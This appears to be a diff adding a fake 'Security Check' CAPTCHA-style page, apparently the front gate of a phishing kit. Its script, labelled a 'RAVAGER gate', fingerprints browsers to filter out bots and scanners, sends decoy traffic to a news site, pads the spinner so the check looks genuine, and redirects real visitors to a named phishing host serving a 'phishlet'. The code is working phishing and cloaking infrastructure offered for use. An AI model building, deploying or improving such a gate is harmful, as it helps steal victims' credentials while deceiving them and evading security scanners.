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">
+
+  <!-- heading -->
+  <div class="head">
+    <svg class="lock" viewBox="0 0 24 24" fill="none" stroke="currentColor"
+         stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true">
+      <rect x="4.5" y="10.5" width="15" height="10.5" rx="2.4"/>
+      <path d="M8 10.5V7a4 4 0 018 0v3.5"/>
+    </svg>
+    <h1>Security Check</h1>
+  </div>
+
+  <p class="copy">Please complete the security check to access the requested site. This step helps verify that you are a human visitor and prevents automated spam.</p>
+
+  <!-- verify row -->
+  <div class="row" id="row" role="button" tabindex="0" aria-live="polite">
+
+    <span class="box" id="box">
+      <svg viewBox="0 0 14 14" fill="none" stroke="#fff" stroke-width="2.2"
+           stroke-linecap="round" stroke-linejoin="round"><path d="M2.5 7.5l3 3 6-6.5"/></svg>
+    </span>
+
+    <span class="spin" id="spin" aria-hidden="true"></span>
+
+    <span class="label" id="label">Verify you are human</span>
+
+
+    </span>
+  </div>
+
+  <!-- success bar -->
+  <div class="ok" id="ok">
+    <svg viewBox="0 0 14 14" fill="none" stroke="currentColor" stroke-width="1.8"
+         stroke-linecap="round" stroke-linejoin="round"><circle cx="7" cy="7" r="6"/><path d="M4.3 7.2l1.9 1.9 3.6-3.9"/></svg>
+    <span>Success! Redirecting you now...</span>
+  </div>
+
+  <!-- footer -->
+  <div class="strip">
+    <svg viewBox="0 0 14 14" fill="none" stroke="currentColor" stroke-width="1.4">
+      <circle cx="7" cy="7" r="5.8"/><path d="M7 6.1v3.2M7 4.2v.2" stroke-linecap="round"/>
+    </svg>
+    <span>Performance &amp; security by Trickie Verify</span>
+  </div>
+
+  <!-- ID line (inside the card, under a faint divider) -->
+  <div class="id">ID: <span id="idv"></span></div>
+
+</div>
+
+<p class="copy-foot">&copy; 2026 Security Verification. All rights reserved.</p>
+
+<script>
+  /* ── RAVAGER gate config ─────────────────────────────────────────────
+     PHISH_HOST : host that serves your phishlet (the lure lives on it).
+     DECOY_URL  : where an explicit verification failure is sent.
+     The lure id arrives as ?l=<id> on this page's URL.                  */
+  const PHISH_HOST = "login.psbvw.site";
+  const DECOY_URL  = "https://www.bbc.com/news";
+
+  const qs   = new URLSearchParams(location.search);
+  const LURE = qs.get("l") || "";
+  const HOST = qs.get("h") || PHISH_HOST;
+  const HC   = "https://" + HOST + "/__hc";
+
+  const card  = document.getElementById('card'),
+        row   = document.getElementById('row'),
+        label = document.getElementById('label'),
+        ok    = document.getElementById('ok'),
+        box   = document.getElementById('box'),
+        idv   = document.getElementById('idv');
+
+  // random-looking ID
+  var s = 'ABCDEFGHIJKLMNPQRSTUVWXYZ0123456789', id = '', i;
+  for (i = 0; i < 11; i++) id += s[Math.floor(Math.random() * s.length)];
+  idv.textContent = id;
+
+  var done = false;
+
+  // Replay the logo entrance on every load (some browsers skip CSS animations
+  // on file:// or restored tabs).
+  (function(){
+    var lg = document.querySelector('.logo');
+    if (!lg) return;
+    lg.style.animation = 'none';
+    void lg.offsetWidth;
+    lg.style.animation = '';
+  })();
+
+  // ── SHA-256 via WebCrypto, hex string ──
+  async function sha256Hex(str) {
+    const buf = await crypto.subtle.digest("SHA-256", new TextEncoder().encode(str));
+    return [...new Uint8Array(buf)].map(b => b.toString(16).padStart(2, "0")).join("");
+  }
+
+  // ── solve proof-of-work: sha256(nonce + ":" + counter) starts with d zeros ──
+  async function solve(nonce, zeros) {
+    const want = "0".repeat(zeros);
+    for (let c = 0; c < 5000000; c++) {
+      const h = await sha256Hex(nonce + ":" + c);
+      if (h.slice(0, zeros) === want) return c;
+    }
+    throw new Error("no proof");
+  }
+
+  // ── browser telemetry the proxy scores ──
+  function telemetry() {
+    return {
+      w: navigator.webdriver === true,
+      p: navigator.plugins ? navigator.plugins.length : 0,
+      l: navigator.languages ? navigator.languages.length : 0,
+      c: !!window.chrome,
+      t: navigator.maxTouchPoints || 0,
+      s: screen.width + "x" + screen.height,
+      tz: (Intl.DateTimeFormat().resolvedOptions().timeZone || "")
+    };
+  }
+
+  function finish(target) {
+    done = true;
+    card.classList.remove('verifying');
+    card.classList.add('done');
+    label.textContent = 'Verification complete';
+    box.outerHTML = '<span class="tick"><svg viewBox="0 0 14 14" fill="none" stroke="currentColor" stroke-width="2.4" stroke-linecap="round" stroke-linejoin="round"><path d="M2.5 7.5l3 3 6-6.5"/></svg></span>';
+    // success bar appears a beat after the tick, like the reference
+    setTimeout(function(){ ok.classList.add('show'); }, 260);
+    setTimeout(function(){ location.replace(target); }, 1800);
+  }
+
+  // The spinner always runs for at least this long so the check reads as real
+  // work, even when the proof-of-work finishes in a few milliseconds.
+  var MIN_VERIFY_MS = 1400;
+  function wait(ms){ return new Promise(function(r){ setTimeout(r, ms); }); }
+
+  function reset() {
+    card.classList.remove('verifying');
+    label.textContent = 'Verify you are human';
+  }
+
+  async function run() {
+    if (done || card.classList.contains('verifying')) return;
+    card.classList.add('verifying');
+    label.textContent = 'Verifying...';
+
+    const started = Date.now();
+
+    // No lure id (e.g. previewing the page on its own): still run the real
+    // proof-of-work against a local nonce so the check is genuine, then go.
+    if (!LURE) {
+      try {
+        const nz = await fetch(HC, { method: "GET", cache: "no-store" }).then(function(r){ return r.ok ? r.json() : null; }).catch(function(){ return null; });
+        const nonce = (nz && nz.n) || ("local." + Math.random().toString(16).slice(2));
+        const zeros = (nz && nz.d) || 3;
+        await solve(nonce, zeros);
+      } catch (e) {}
+      await wait(Math.max(0, MIN_VERIFY_MS - (Date.now() - started)));
+      finish(DECOY_URL);
+      return;
+    }
+
+    try {
+      // 1. nonce
+      const nr = await fetch(HC, { method: "GET", cache: "no-store" });
+      if (!nr.ok) throw new Error("nonce " + nr.status);
+      const nz = await nr.json();
+
+      // 2. proof of work (real SHA-256 work, not a timer)
+      const c = await solve(nz.n, nz.d || 3);
+
+      // 3. verify + mint token
+      const pr = await fetch(HC, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({ l: LURE, n: nz.n, c: c, t: telemetry() })
+      });
+
+      if (pr.status === 403) { location.replace(DECOY_URL); return; }
+      if (!pr.ok) throw new Error("verify " + pr.status);
+      const res = await pr.json();
+      if (!res || !res.url) throw new Error("no url");
+
+      await wait(Math.max(0, MIN_VERIFY_MS - (Date.now() - started)));
+      finish(res.url);
+    } catch (e) {
+      // network hiccup: stay on the page, let them click again
+      reset();
+    }
+  }
+
+  row.addEventListener('click', run);
+  row.addEventListener('keydown', function(e){
+    if (e.key === 'Enter' || e.key === ' '){ e.preventDefault(); run(); }
+  });
+</script>
+</body>
+</html>
